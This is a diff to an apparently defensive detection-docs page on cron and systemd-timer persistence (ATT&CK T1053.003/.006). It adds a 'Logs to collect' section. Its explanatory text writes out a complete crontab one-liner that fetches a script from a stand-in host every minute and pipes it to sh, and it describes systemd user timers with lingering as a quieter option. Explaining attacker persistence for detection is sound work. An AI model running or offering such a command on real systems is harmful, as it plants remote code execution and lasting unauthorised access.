@@ -11,6 +11,10 @@ attack: ["T1053.003", "T1053.006"]
 > 2. Add `.timer` and `.service` files under any `systemd/system/` or `systemd/user/` directory, including `~/.config/systemd/user/`, which needs no root.
 > 3. Exclude your package managers and configuration management by full binary path in a [filter file](/docs/filtering).
 
+## Logs to collect
+
+<LogsToCollect />
+
 ## Persistence without root
 
 Once an attacker has code execution as `www-data` through a web shell, they want a way back in that survives the next deploy. The usual answer is one line, `(crontab -l; echo '* * * * * curl -s http://203.0.113.10/u.sh | sh') | crontab -`, which needs no privileges because every user may own a crontab. A more careful operator writes a systemd user timer instead. `systemctl --user enable` plus `loginctl enable-linger` keeps it running after logout, and fewer teams look in `~/.config/systemd/user/` than in `crontab -l`.
